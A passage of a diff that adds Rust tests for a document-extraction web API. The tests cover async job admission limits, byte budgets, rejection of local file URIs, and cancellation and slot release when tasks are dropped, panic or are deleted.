+                    Err("cancelled".to_string())
+                };
+                settle_job(&store, &job_id, std::time::Duration::from_millis(20), Some(token), work).await;
+            })
+        };
+
+        let deadline = web_time::Instant::now() + std::time::Duration::from_secs(5);
+        while store.get(&job_id).is_none_or(|s| s.state != JobState::Failed) {
+            assert!(web_time::Instant::now() < deadline, "the job never failed on timeout");
+            tokio::time::sleep(std::time::Duration::from_millis(5)).await;
+        }
+        assert!(!stopped.load(Ordering::SeqCst), "the work must still be running");
+        assert_eq!(
+            slots.available_permits(),
+            0,
+            "the slot must stay held while the work runs"
+        );
+
+        task.await.expect("the job task finishes");
+        assert!(stopped.load(Ordering::SeqCst));
+        assert_eq!(slots.available_permits(), 1, "the slot returns once the work stops");
+    }
+
+    #[cfg(feature = "api")]
     #[tokio::test]
     async fn test_extract_async_returns_job_id() {
         let app = test_router();
@@ -1949,6 +2928,401 @@ mod tests {
             .expect("body bytes readable");
         let resp: AsyncJobResponse = serde_json::from_slice(&bytes).expect("response parses as AsyncJobResponse");
         assert!(!resp.job_id.is_empty(), "job_id must be non-empty");
+    }
+
+    #[cfg(feature = "api")]
+    #[tokio::test]
+    async fn test_extract_async_rejects_local_uri_before_admission() {
+        use crate::api::jobs::{JobStore, MAX_ACTIVE_JOBS};
+
+        for active_count in [0, MAX_ACTIVE_JOBS] {
+            let job_store = Arc::new(JobStore::new());
+            for _ in 0..active_count {
+                job_store.create_job().expect("slot available");
+            }
+            let app = test_router_with_store(Arc::clone(&job_store)).layer(axum::Extension(DisallowLocalUriInputs));
+            let body = serde_json::json!({"inputs": [{"uri": "file:///local-document.pdf"}]});
+
+            let response = app
+                .oneshot(
+                    Request::builder()
+                        .method("POST")
+                        .uri("/extract-async")
+                        .header("content-type", "application/json")
+                        .body(Body::from(body.to_string()))
+                        .expect("valid request"),
+                )
+                .await
+                .expect("handler responded");
+
+            let expected = if active_count == MAX_ACTIVE_JOBS {
+                StatusCode::TOO_MANY_REQUESTS
+            } else {
+                StatusCode::BAD_REQUEST
+            };
+            assert_eq!(response.status(), expected, "active jobs: {active_count}");
+            assert_eq!(job_store.active_count(), active_count);
+        }
+    }
+
+    #[cfg(feature = "api")]
+    #[tokio::test]
+    async fn test_extract_async_returns_429_at_active_job_limit() {
+        let job_store = std::sync::Arc::new(crate::api::jobs::JobStore::new());
+        for _ in 0..crate::api::jobs::MAX_ACTIVE_JOBS {
+            job_store.create_job().expect("slot available");
+        }
+        let app = test_router_with_store(std::sync::Arc::clone(&job_store));
+        let body = serde_json::json!({"inputs": [{"kind": "text", "text": "Example", "config": {"force_ocr": false}}]});
+
+        let response = app
+            .oneshot(
+                Request::builder()
+                    .method("POST")
+                    .uri("/extract-async")
+                    .header("content-type", "application/json")
+                    .body(Body::from(body.to_string()))
+                    .expect("valid request"),
+            )
+            .await
+            .expect("handler responded");
+
+        assert_eq!(response.status(), StatusCode::TOO_MANY_REQUESTS);
+        assert_eq!(job_store.active_count(), crate::api::jobs::MAX_ACTIVE_JOBS);
+    }
+
+    #[cfg(feature = "api")]
+    #[tokio::test]
+    async fn should_refuse_async_jobs_beyond_the_queued_byte_budget() {
+        use crate::api::jobs::{JobStore, now_rfc3339};
+
+        let slots = Arc::new(tokio::sync::Semaphore::new(0));
+        let job_store = Arc::new(JobStore::with_execution_slots(Some(slots)).with_max_queued_bytes(Some(10)));
+        let app = test_router_with_store(Arc::clone(&job_store));
+        let submit = |body: &'static str, content_length: Option<&'static str>| {
+            let app = app.clone();
+            async move {
+                let mut request = Request::builder()
+                    .method("POST")
+                    .uri("/extract-async")
+                    .header("content-type", "application/json");
+                if let Some(length) = content_length {
+                    request = request.header("content-length", length);
+                }
+                app.oneshot(request.body(Body::from(body)).expect("valid request"))
+                    .await
+                    .expect("handler responded")
+            }
+        };
+        const SIX_BYTES: &str = r#"{"inputs":[{"kind":"text","text":"abcdef","mime_type":"text/plain"}]}"#;
+
+        let accepted = submit(SIX_BYTES, None).await;
+        assert_eq!(accepted.status(), StatusCode::ACCEPTED);
+        let body = axum::body::to_bytes(accepted.into_body(), 1024).await.unwrap();
+        let job_id = serde_json::from_slice::<serde_json::Value>(&body).unwrap()["job_id"]
+            .as_str()
+            .unwrap()
+            .to_string();
+
+        assert_eq!(submit(SIX_BYTES, None).await.status(), StatusCode::TOO_MANY_REQUESTS);
+        assert_eq!(job_store.active_count(), 1);
+        assert_eq!(
+            submit("{not json", Some("9")).await.status(),
+            StatusCode::TOO_MANY_REQUESTS,
+            "a declared length over the budget is refused before the body is parsed"
+        );
+
+        job_store.cancel(&job_id, now_rfc3339());
+        tokio::time::timeout(std::time::Duration::from_secs(5), async {
+            while !job_store.has_byte_room(10) || job_store.queued_bytes() != 0 {
+                tokio::time::sleep(std::time::Duration::from_millis(10)).await;
+            }
+        })
+        .await
+        .expect("a finished job must return its bytes");
+        assert_eq!(submit(SIX_BYTES, None).await.status(), StatusCode::ACCEPTED);
+    }
+
+    #[cfg(feature = "api")]
+    #[tokio::test]
+    async fn should_return_429_for_a_full_job_store_before_parsing_the_body() {
+        let job_store = Arc::new(crate::api::jobs::JobStore::new());
+        for _ in 0..crate::api::jobs::MAX_ACTIVE_JOBS {
+            job_store.create_job().expect("slot available");
+        }
+        let app = test_router_with_store(Arc::clone(&job_store));
+
+        let response = app
+            .oneshot(
+                Request::builder()
+                    .method("POST")
+                    .uri("/extract-async")
+                    .header("content-type", "application/json")
+                    .body(Body::from("{not json"))
+                    .expect("valid request"),
+            )
+            .await
+            .expect("handler responded");
+
+        assert_eq!(response.status(), StatusCode::TOO_MANY_REQUESTS);
+    }
+
+    #[cfg(feature = "api")]
+    #[tokio::test]
+    async fn should_reject_saturated_async_upload_before_converting_its_bytes() {
+        use crate::api::jobs::{JobStore, MAX_ACTIVE_JOBS, now_rfc3339};
+
+        struct Upload {
+            job_store: Arc<JobStore>,
+            job_id: String,
+        }
+
+        impl AsRef<[u8]> for Upload {
+            fn as_ref(&self) -> &[u8] {
+                b"Example"
+            }
+        }
+
+        impl Drop for Upload {
+            fn drop(&mut self) {
+                self.job_store.cancel(&self.job_id, now_rfc3339());
+            }
+        }
+
+        let job_store = Arc::new(JobStore::new());
+        for _ in 1..MAX_ACTIVE_JOBS {
+            job_store.create_job().expect("slot available");
+        }
+        // Copying these bytes into a core input drops the owner and frees a slot. ~keep
+        let data = Bytes::from_owner(Upload {
+            job_store: Arc::clone(&job_store),
+            job_id: job_store.create_job().expect("last slot available"),
+        });
+        assert_eq!(job_store.active_count(), MAX_ACTIVE_JOBS);
+
+        let request = UnifiedExtractRequest {
+            inputs: vec![ApiExtractInput::Bytes {
+                data,
+                mime_type: "text/plain".into(),
+                file_name: Some("example.txt".into()),
+                config: None,
+                use_layout_for_markdown: None,
+                pdf_page_limit: None,
+            }],
+            config: None,
+            output_format: None,
+            pdf_passwords: Vec::new(),
+            use_toon: false,
+            include_image_data: false,
+        };
+        let error = extract_async_handler(
+            State(test_api_state(Arc::clone(&job_store))),
+            None,
+            JobCapacity,
+            request,
+        )
+        .await
+        .expect_err("admission must see the upload owner still holding the last slot");
+
+        assert_eq!(error.status, StatusCode::TOO_MANY_REQUESTS);
+        assert_eq!(job_store.active_count(), MAX_ACTIVE_JOBS - 1);
+    }
+
+    #[cfg(feature = "api")]
+    #[tokio::test]
+    async fn test_extract_async_rejects_invalid_per_input_config_before_admission() {
+        use crate::api::jobs::{JobStore, MAX_ACTIVE_JOBS};
+
+        for active_count in [0, MAX_ACTIVE_JOBS] {
+            let job_store = Arc::new(JobStore::new());
+            for _ in 0..active_count {
+                job_store.create_job().expect("slot available");
+            }
+            let app = test_router_with_store(Arc::clone(&job_store));
+            let body = serde_json::json!({
+                "inputs": [{"kind": "text", "text": "Example", "config": {"force_ocr": "invalid"}}]
+            });
+            let response = app
+                .oneshot(
+                    Request::builder()
+                        .method("POST")
+                        .uri("/extract-async")
+                        .header("content-type", "application/json")
+                        .body(Body::from(body.to_string()))
+                        .expect("valid request"),
+                )
+                .await
+                .expect("handler responded");
+
+            if active_count == MAX_ACTIVE_JOBS {
+                assert_eq!(response.status(), StatusCode::TOO_MANY_REQUESTS);
+                assert_eq!(job_store.active_count(), active_count);
+                continue;
+            }
+            assert_eq!(response.status(), StatusCode::BAD_REQUEST);
+            let body = axum::body::to_bytes(response.into_body(), usize::MAX).await.unwrap();
+            let error: serde_json::Value = serde_json::from_slice(&body).unwrap();
+            assert!(
+                error["message"]
+                    .as_str()
+                    .expect("error message")
+                    .contains("Invalid per-input configuration")
+            );
+            assert_eq!(job_store.active_count(), active_count);
+        }
+    }
+
+    #[cfg(feature = "api")]
+    #[tokio::test]
+    async fn test_job_abort_guard_fails_job_when_task_panics() {
+        use crate::api::types::JobState;
+
+        let job_store = std::sync::Arc::new(crate::api::jobs::JobStore::new());
+        let job_id = job_store.create_job().expect("slot available");
+        let guard = JobAbortGuard {
+            store: std::sync::Arc::clone(&job_store),
+            job_id: job_id.clone(),
+            _input_bytes: job_store.reserve_bytes(0).expect("zero bytes always fit"),
+        };
+
+        let task = tokio::spawn(async move {
+            let _guard = guard;
+            panic!("extractor crashed");
+        });
+        assert!(task.await.is_err());
+
+        assert_eq!(job_store.get(&job_id).unwrap().state, JobState::Failed);
+        assert_eq!(job_store.active_count(), 0);
+    }
+
+    /// Dropping a task while blocking extraction is held must signal the job's token and
+    /// only then show the job as `Failed` with its slot free. An observer thread reads the
+    /// store in a tight loop and checks the token the moment it sees `Failed`.
+    #[cfg(feature = "api")]
+    #[test]
+    fn test_dropped_task_cancels_token_before_job_fails() {
+        use crate::api::types::JobState;
+        use std::sync::atomic::{AtomicBool, Ordering};
+        use std::time::Duration;
+        use web_time::Instant;
+
+        for run in 0..100 {
+            let job_store = std::sync::Arc::new(crate::api::jobs::JobStore::new());
+            let job_id = job_store.create_job().expect("slot available");
+            let token = job_store
+                .cancellation_token(&job_id)
+                .expect("token registered on create");
+            let guard = JobAbortGuard {
+                store: std::sync::Arc::clone(&job_store),
+                job_id: job_id.clone(),
+                _input_bytes: job_store.reserve_bytes(0).expect("zero bytes always fit"),
+            };
+
+            let runtime = tokio::runtime::Builder::new_current_thread()
+                .build()
+                .expect("runtime builds");
+            runtime.spawn(async move {
+                let _guard = guard;
+                std::future::pending::<()>().await;
+            });
+            runtime.block_on(tokio::task::yield_now());
+
+            // Blocking work that only stops when its token fires; it outlives the task.
+            let work_token = token.clone();
+            let work_started = std::sync::Arc::new(AtomicBool::new(false));
+            let work_started_flag = std::sync::Arc::clone(&work_started);
+            let work = std::thread::spawn(move || {
+                work_started_flag.store(true, Ordering::SeqCst);
+                let deadline = Instant::now() + Duration::from_secs(5);
+                while !work_token.is_cancelled() {
+                    if Instant::now() > deadline {
+                        return false;
+                    }
+                    std::thread::yield_now();
+                }
+                true
+            });
+            while !work_started.load(Ordering::SeqCst) {
+                std::thread::yield_now();
+            }
+
+            let observer_store = std::sync::Arc::clone(&job_store);
+            let observer_id = job_id.clone();
+            let observer_token = token.clone();
+            let observer = std::thread::spawn(move || {
+                let deadline = Instant::now() + Duration::from_secs(5);
+                loop {
+                    if observer_store
+                        .get(&observer_id)
+                        .is_some_and(|s| s.state == JobState::Failed)
+                    {
+                        return Some(observer_token.is_cancelled());
+                    }
+                    if Instant::now() > deadline {
+                        return None;
+                    }
+                }
+            });
+
+            drop(runtime);
+
+            assert!(
+                work.join().unwrap(),
+                "run {run}: blocking work never saw its token fire"
+            );
+            assert_eq!(
+                observer.join().unwrap(),
+                Some(true),
+                "run {run}: the job showed Failed before its token was cancelled"
+            );
+            assert_eq!(job_store.get(&job_id).unwrap().state, JobState::Failed);
+            assert_eq!(job_store.active_count(), 0, "run {run}: the slot was not released");
+        }
+    }
+
+    /// A task dropped before its first poll (runtime shutdown right after the
+    /// submission) must still release the job's slot, which is why the guard is
+    /// built before the future is spawned.
+    #[cfg(feature = "api")]
+    #[test]
+    fn test_extract_async_task_dropped_before_first_poll_fails_job() {
+        use crate::api::types::JobState;
+
+        let job_store = std::sync::Arc::new(crate::api::jobs::JobStore::new());
+        let app = test_router_with_store(std::sync::Arc::clone(&job_store));
+        let body = serde_json::json!({"inputs": [{"uri": "https://example.com/doc.pdf"}]});
+
+        let runtime = tokio::runtime::Builder::new_current_thread()
+            .enable_all()
+            .build()
+            .expect("runtime builds");
+        let job_id = runtime.block_on(async {
+            let response = app
+                .oneshot(
+                    Request::builder()
+                        .method("POST")
+                        .uri("/extract-async")
+                        .header("content-type", "application/json")
+                        .body(Body::from(body.to_string()))
+                        .expect("valid request"),
+                )
+                .await
+                .expect("handler responded");
+            assert_eq!(response.status(), StatusCode::ACCEPTED);
+            let bytes = axum::body::to_bytes(response.into_body(), usize::MAX)
+                .await
+                .expect("body bytes readable");
+            serde_json::from_slice::<AsyncJobResponse>(&bytes)
+                .expect("response parses")
+                .job_id
+        });
+
+        // The task was spawned but never polled: it has not moved the job to Running. ~keep
+        assert_eq!(job_store.get(&job_id).unwrap().state, JobState::Pending);
+        drop(runtime);
+
+        assert_eq!(job_store.get(&job_id).unwrap().state, JobState::Failed);
+        assert_eq!(job_store.active_count(), 0);
     }
 
     #[cfg(feature = "api")]
@@ -2052,6 +3426,94 @@ mod tests {
         let status: JobStatus = serde_json::from_slice(&delete_bytes).expect("response is JobStatus");
         assert_eq!(status.job_id, job_id);
         assert_eq!(status.state, JobState::Cancelled);
+    }
+
+    /// A multipart upload of the probe's content, posted to `uri`.
+    fn probe_request(uri: &str, probe: &crate::cancellation::probe::Probe) -> Request<Body> {
+        let mut request = multipart_file_request(
+            "probeboundary",
+            "probe.txt",
+            "text/plain",
+            probe.content().as_bytes(),
+            None,
+        );
+        *request.uri_mut() = uri.parse().expect("valid uri");
+        request
+    }
+
+    const PROBE_CHILD_ROOT: &str = "XBERG_API_HANDLERS_PROBE_CHILD";
+
+    fn run_probe_child(child: &str) {
+        let module = module_path!().split_once("::").expect("crate module prefix").1;
+        let qualified = format!("{module}::{child}");
+        crate::utils::test_support::run_child_test(&qualified, PROBE_CHILD_ROOT, child, |_| {});
+    }
+
+    fn in_probe_child() -> bool {
+        crate::utils::test_support::child_test_root(PROBE_CHILD_ROOT).is_some()
+    }
+
+    #[cfg(feature = "api")]
+    #[test]
+    fn dropping_a_sync_request_cancels_its_extraction() {
+        run_probe_child("dropping_a_sync_request_cancels_its_extraction_child");
+    }
+
+    #[cfg(feature = "api")]
+    #[tokio::test]
+    #[ignore = "run in an isolated subprocess by dropping_a_sync_request_cancels_its_extraction"]
+    async fn dropping_a_sync_request_cancels_its_extraction_child() {
+        if !in_probe_child() {
+            return;
+        }
+        let mut probe = crate::cancellation::probe::Probe::register("api-sync");
+        let router = Router::new()
+            .route("/extract", post(extract_handler))
+            .with_state(test_api_state(Arc::new(crate::api::jobs::JobStore::new())));
+        let request = tokio::spawn(router.oneshot(probe_request("/extract", &probe)));
+        let token = probe.token().await;
+        assert!(!token.is_cancelled());
+
+        request.abort();
+
+        crate::cancellation::probe::assert_cancelled(&token).await;
+    }
+
+    #[cfg(feature = "api")]
+    #[test]
+    fn deleting_an_async_job_cancels_its_extraction() {
+        run_probe_child("deleting_an_async_job_cancels_its_extraction_child");
+    }
+
+    #[cfg(feature = "api")]
+    #[tokio::test]
+    #[ignore = "run in an isolated subprocess by deleting_an_async_job_cancels_its_extraction"]
+    async fn deleting_an_async_job_cancels_its_extraction_child() {
+        if !in_probe_child() {
+            return;
+        }
+        let mut probe = crate::cancellation::probe::Probe::register("api-job");
+        let router = test_router();
+        let response = router
+            .clone()
+            .oneshot(probe_request("/extract-async", &probe))
+            .await
+            .expect("POST handler responded");
+        let bytes = axum::body::to_bytes(response.into_body(), usize::MAX)
+            .await
+            .expect("POST body bytes readable");
+        let job: AsyncJobResponse = serde_json::from_slice(&bytes).expect("POST response parses");
+        let token = probe.token().await;
+        assert!(!token.is_cancelled());
+
+        let delete = Request::builder()
+            .method("DELETE")
+            .uri(format!("/jobs/{}", job.job_id))
+            .body(Body::empty())
+            .expect("valid request");
+        router.oneshot(delete).await.expect("DELETE handler responded");
+
+        crate::cancellation::probe::assert_cancelled(&token).await;
     }
 
     #[cfg(feature = "api")]
@@ -2217,6 +3679,67 @@ mod tests {
             final_status.result.is_some(),
             "completed job must carry an extraction result"
         );
+    }
+
+    /// Submission returns 202 at once while every job execution slot is held; the job stays
+    /// `Pending` until a slot frees, then completes.
+    #[cfg(feature = "api")]
+    #[tokio::test]
+    async fn test_extract_async_job_waits_for_a_free_extraction_slot() {
+        use crate::api::types::JobState;
+
+        let slots = Arc::new(tokio::sync::Semaphore::new(1));
+        let job_store = Arc::new(crate::api::jobs::JobStore::with_execution_slots(Some(Arc::clone(
+            &slots,
+        ))));
+        let app = test_router_with_store(Arc::clone(&job_store));
+        let running_job = Arc::clone(&slots).acquire_owned().await.expect("semaphore open");
+        let body = serde_json::json!({"inputs": [{"kind": "text", "text": "Example"}]});
+
+        let response = tokio::time::timeout(
+            std::time::Duration::from_secs(2),
+            app.oneshot(
+                Request::builder()
+                    .method("POST")
+                    .uri("/extract-async")
+                    .header("content-type", "application/json")
+                    .body(Body::from(body.to_string()))
+                    .expect("valid request"),
+            ),
+        )
+        .await
+        .expect("submission must not wait for an execution slot")
+        .expect("handler responded");
+        assert_eq!(response.status(), StatusCode::ACCEPTED);
+        let bytes = axum::body::to_bytes(response.into_body(), usize::MAX)
+            .await
+            .expect("body bytes readable");
+        let job_id = serde_json::from_slice::<AsyncJobResponse>(&bytes)
+            .expect("response parses")
+            .job_id;
+
+        tokio::time::sleep(std::time::Duration::from_millis(300)).await;
+        assert_eq!(
+            job_store.get(&job_id).unwrap().state,
+            JobState::Pending,
+            "the job must not run while the only slot is held"
+        );
+
+        drop(running_job);
+        let deadline = tokio::time::Instant::now() + std::time::Duration::from_secs(5);
+        loop {
+            let state = job_store.get(&job_id).unwrap().state.clone();
+            // The task drops its slot just after it publishes `Completed`. ~keep
+            if state == JobState::Completed && slots.available_permits() == 1 {
+                break;
+            }
+            assert!(
+                tokio::time::Instant::now() < deadline,
+                "job did not complete and release its slot: {state:?}, {} free",
+                slots.available_permits()
+            );
+            tokio::time::sleep(std::time::Duration::from_millis(20)).await;
+        }
     }
 
     #[cfg(feature = "api")]
